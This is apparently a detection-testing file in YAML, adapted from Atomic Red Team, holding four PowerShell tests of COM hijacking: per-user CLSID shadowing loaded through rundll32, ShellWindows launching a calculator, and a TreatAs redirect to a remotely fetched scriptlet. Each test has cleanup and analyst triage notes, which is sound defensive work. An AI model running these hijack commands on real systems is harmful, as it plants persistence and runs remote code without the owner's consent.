@@ -1,0 +1,340 @@
+attack_technique: T1546.015
+display_name: 'Event Triggered Execution: Component Object Model Hijacking'
+tactics:
+  - persistence
+  - privilege-escalation
+description: Adversaries register COM classes per user (HKCU) that shadow the machine-wide registration of a CLSID
+  that Windows or applications load, so their DLL or script runs whenever that object is created, without administrator
+  rights.
+defenses:
+  - Monitoring HKCU\Software\Classes\CLSID for keys that shadow HKLM registrations.
+  - Application control that blocks DLLs and scriptlets from user-writable folders.
+  - Alerting on rundll32 -sta/-localserver and on scrobj.dll fetching URLs.
+tests:
+  - id: cc4b48fa-6f7c-4ec5-9107-e3d9bf4dabc6
+    name: Per-user InprocServer32 hijack loaded with rundll32 -sta
+    description: Shadows the MSAA AccPropServices CLSID with a per-user (HKCU) registration whose InprocServer32 points
+      at ART's test DLL, then has rundll32 -sta instantiate the CLSID so COM loads the DLL from the hijacked registration.
+    source:
+      type: art
+      art_guid: 48117158-d7be-441b-bc6a-d9e36e47b52b
+      art_name: COM Hijacking - InprocServer32
+      changes: The DLL comes from the hash-pinned manifest; skipped if a per-user registration for the CLSID already
+        exists, so cleanup can simply remove the test's key (ART exports and re-imports it); success checks rundll32
+        loaded the DLL; cleanup stops only the rundll32 the test started (the DLL's message box keeps it open).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      clsid_threading:
+        description: ThreadingModel value.
+        type: string
+        default: Apartment
+      clsid:
+        description: CLSID to shadow.
+        type: string
+        default: '{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}'
+      clsid_description:
+        description: Default value of the CLSID key.
+        type: string
+        default: MSAA AccPropServices
+    dependencies:
+      - tool: art-t1546-015-atomictest-dll
+      - check: if ((Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}')) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: None of the per-user registry keys the test creates exist yet (the test never overwrites a real
+          per-user registration)
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-rundll32.txt"
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-calc.txt"
+        $clsidKey = 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}'
+        New-Item -Path $clsidKey -Value '#{clsid_description}' -Force | Out-Null
+        New-Item -Path "$clsidKey\InprocServer32" -Value "#{tool:art-t1546-015-atomictest-dll}" -Force | Out-Null
+        New-ItemProperty -Path "$clsidKey\InprocServer32" -Name ThreadingModel -Value '#{clsid_threading}' -PropertyType String -Force | Out-Null
+        $p = Start-Process -FilePath "$env:SystemRoot\System32\rundll32.exe" -ArgumentList '-sta #{clsid}' -PassThru
+        $loaded = $false
+        for ($i = 0; $i -lt 15 -and -not $loaded; $i++) { Start-Sleep -Seconds 1; $loaded = [bool](Get-Process -Id $p.Id -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Modules -ErrorAction SilentlyContinue | Where-Object { $_.FileName -like "*AtomicTest.dll" }) }
+        if (-not $loaded) { Write-Error "rundll32 did not load the hijacking DLL"; exit 1 }
+        Write-Output "rundll32 loaded AtomicTest.dll through the per-user CLSID"
+        exit 0
+    success_criteria: rundll32 loads AtomicTest.dll within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") { @(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}' -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}')) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt")
+          if (@(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-rundll32.txt" -Force
+        }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: New keys under HKCU\Software\Classes\CLSID that shadow a CLSID registered in HKLM (InprocServer32, LocalServer32,
+        TreatAs, ScriptletURL); rundll32.exe -sta or -localserver with a CLSID; scrobj.dll fetching scriptlets from
+        URLs.
+      false_positives: A few applications register per-user COM classes; they do not shadow Windows CLSIDs or point
+        at DLLs in temp folders.
+    references:
+      - https://attack.mitre.org/techniques/T1546/015/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.015/T1546.015.yaml
+
+  - id: bd012414-9489-4e42-bcb5-411864333e22
+    name: Program started through the ShellWindows COM object
+    description: Creates the ShellWindows COM object (CLSID 9BA05972-...) from PowerShell and calls ShellExecute on
+      it, so Explorer, not PowerShell, starts cmd.exe /c calc.exe.
+    source:
+      type: art
+      art_guid: 752191b1-7c71-445c-9dbe-21bb031b18eb
+      art_name: Powershell Execute COM Object
+      changes: Runs only in an interactive desktop session (ShellWindows needs Explorer); success checks a calculator
+        started; cleanup stops only calculators the test started (ART stops every process matching *calc).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: |-
+          $s = (Get-Process -Id $PID).SessionId
+          if ($s -gt 0 -and (Get-Process -Name explorer -ErrorAction SilentlyContinue | Where-Object SessionId -eq $s)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The test runs in an interactive desktop session
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-calc.txt"
+        $o = [activator]::CreateInstance([type]::GetTypeFromCLSID("9BA05972-F6A8-11CF-A442-00A0C90A8F39"))
+        $item = $o.Item()
+        $item.Document.Application.ShellExecute("cmd.exe", "/c calc.exe", "C:\windows\system32", $null, 0)
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        exit 0
+    success_criteria: A calculator starts within 15 seconds, as a child of Explorer.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1546.015-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: explorer.exe starting cmd.exe or other programs right after a script used ShellWindows or ShellBrowserWindow
+        COM objects (parent-process spoofing through DCOM).
+      false_positives: Rare; some automation tools drive Explorer this way.
+    references:
+      - https://attack.mitre.org/techniques/T1546/015/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.015/T1546.015.yaml
+
+  - id: 594e337b-bd7f-4a90-adf4-4690b3fc5229
+    name: Per-user CLSID hijack loaded with rundll32 -localserver
+    description: Shadows the MSAA AccPropServices CLSID per user with an InprocServer32 pointing at ART's calculator
+      DLL and starts rundll32 -localserver with the CLSID, which loads the DLL; the DLL starts the calculator.
+    source:
+      type: art
+      art_guid: 123520cc-e998-471b-a920-bd28e3feafa0
+      art_name: COM Hijacking with RunDLL32 (Local Server Switch)
+      changes: The DLL comes from the hash-pinned manifest; skipped if a per-user registration for the CLSID already
+        exists or the Visual C++ runtime the DLL needs is missing; success checks a calculator started; cleanup removes
+        the key and stops only processes the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      clsid_threading:
+        description: ThreadingModel value.
+        type: string
+        default: Both
+      clsid:
+        description: CLSID to shadow.
+        type: string
+        default: '{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}'
+      clsid_description:
+        description: Default value of the CLSID key.
+        type: string
+        default: MSAA AccPropServices
+    dependencies:
+      - tool: art-t1546-015-calc-dll
+      - check: if ((Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}')) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: None of the per-user registry keys the test creates exist yet (the test never overwrites a real
+          per-user registration)
+      - check: if (Test-Path "$env:SystemRoot\System32\vcruntime140.dll") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The Visual C++ 2015-2022 runtime (vcruntime140.dll) is installed
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-rundll32.txt"
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-calc.txt"
+        $clsidKey = 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}'
+        New-Item -Path $clsidKey -Value '#{clsid_description}' -Force | Out-Null
+        New-Item -Path "$clsidKey\InprocServer32" -Value "#{tool:art-t1546-015-calc-dll}" -Force | Out-Null
+        New-ItemProperty -Path "$clsidKey\InprocServer32" -Name ThreadingModel -Value '#{clsid_threading}' -PropertyType String -Force | Out-Null
+        Start-Process -FilePath "$env:SystemRoot\System32\rundll32.exe" -ArgumentList '-localserver #{clsid}'
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        exit 0
+    success_criteria: A calculator starts within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") { @(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}' -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\#{clsid}')) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt")
+          if (@(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-rundll32.txt" -Force
+        }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: New keys under HKCU\Software\Classes\CLSID that shadow a CLSID registered in HKLM (InprocServer32, LocalServer32,
+        TreatAs, ScriptletURL); rundll32.exe -sta or -localserver with a CLSID; scrobj.dll fetching scriptlets from
+        URLs.
+      false_positives: A few applications register per-user COM classes; they do not shadow Windows CLSIDs or point
+        at DLLs in temp folders.
+    references:
+      - https://attack.mitre.org/techniques/T1546/015/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.015/T1546.015.yaml
+
+  - id: 7cf67960-79a7-4382-bf5f-963e33758706
+    name: Per-user COM class with a remote scriptlet and a TreatAs redirect
+    description: Registers a per-user COM class (ProgID AtomicTest) served by scrobj.dll from a scriptlet URL, adds
+      a TreatAs redirect from another CLSID to it, and instantiates it with rundll32 -sta; the scriptlet's JScript
+      starts the calculator.
+    source:
+      type: art
+      art_guid: 33eacead-f117-4863-8eb0-5c6304fbfaa9
+      art_name: COM hijacking via TreatAs
+      changes: The scriptlet URL is pinned to ART's commit (ART uses master); skipped if any of the keys already exist;
+        cleanup removes all four keys (ART forgets AtomicTest.1.00) and stops only processes the test started; success
+        checks a calculator started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      scriptlet_url:
+        description: Scriptlet the COM class is served from.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1546.015/src/TreatAs.sct
+    dependencies:
+      - check: if ((Test-Path 'HKCU:\SOFTWARE\Classes\AtomicTest') -or (Test-Path 'HKCU:\SOFTWARE\Classes\AtomicTest.1.00')
+          -or (Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}') -or (Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}'))
+          { exit 1 } else { exit 0 }
+        shell: powershell
+        description: None of the per-user registry keys the test creates exist yet (the test never overwrites a real
+          per-user registration)
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-rundll32.txt"
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1546.015-calc.txt"
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest" /ve /T REG_SZ /d "AtomicTest" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest.1.00" /ve /T REG_SZ /d "AtomicTest" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest\CLSID" /ve /T REG_SZ /d "{00000001-0000-0000-0000-0000FEEDACDC}" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\AtomicTest.1.00\CLSID" /ve /T REG_SZ /d "{00000001-0000-0000-0000-0000FEEDACDC}" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}" /ve /T REG_SZ /d "AtomicTest" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\InprocServer32" /ve /T REG_SZ /d "C:\WINDOWS\system32\scrobj.dll" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\InprocServer32" /v "ThreadingModel" /T REG_SZ /d "Apartment" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\ProgID" /ve /T REG_SZ /d "AtomicTest" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\ScriptletURL" /ve /T REG_SZ /d "#{scriptlet_url}" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}\VersionIndependentProgID" /ve /T REG_SZ /d "AtomicTest" /f | Out-Null
+        reg add "HKEY_CURRENT_USER\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}\TreatAs" /ve /T REG_SZ /d "{00000001-0000-0000-0000-0000FEEDACDC}" /f | Out-Null
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        Start-Process -FilePath "$env:SystemRoot\System32\rundll32.exe" -ArgumentList '-sta "AtomicTest"'
+        $n = 0
+        for ($i = 0; $i -lt 20; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        exit 0
+    success_criteria: A calculator starts within 20 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") { @(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt" -ErrorAction SilentlyContinue)
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") { @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue }
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\AtomicTest' -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\AtomicTest.1.00' -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}' -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path 'HKCU:\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}' -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path 'HKCU:\SOFTWARE\Classes\AtomicTest') -or (Test-Path 'HKCU:\SOFTWARE\Classes\AtomicTest.1.00') -or (Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\{00000001-0000-0000-0000-0000FEEDACDC}') -or (Test-Path 'HKCU:\SOFTWARE\Classes\CLSID\{97D47D56-3777-49FB-8E8F-90D7E30E1A1E}')) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-rundll32.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-rundll32.txt")
+          if (@(Get-Process -Name rundll32 -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-rundll32.txt" -Force
+        }
+        if (Test-Path "$env:TEMP\simtest-T1546.015-calc.txt") {
+          $before = @(Get-Content "$env:TEMP\simtest-T1546.015-calc.txt")
+          if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+          Remove-Item "$env:TEMP\simtest-T1546.015-calc.txt" -Force
+        }
+        exit 0
+    analyst_notes:
+      triage: New keys under HKCU\Software\Classes\CLSID that shadow a CLSID registered in HKLM (InprocServer32, LocalServer32,
+        TreatAs, ScriptletURL); rundll32.exe -sta or -localserver with a CLSID; scrobj.dll fetching scriptlets from
+        URLs. TreatAs values under HKCU.
+      false_positives: A few applications register per-user COM classes; they do not shadow Windows CLSIDs or point
+        at DLLs in temp folders.
+    references:
+      - https://attack.mitre.org/techniques/T1546/015/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1546.015/T1546.015.yaml
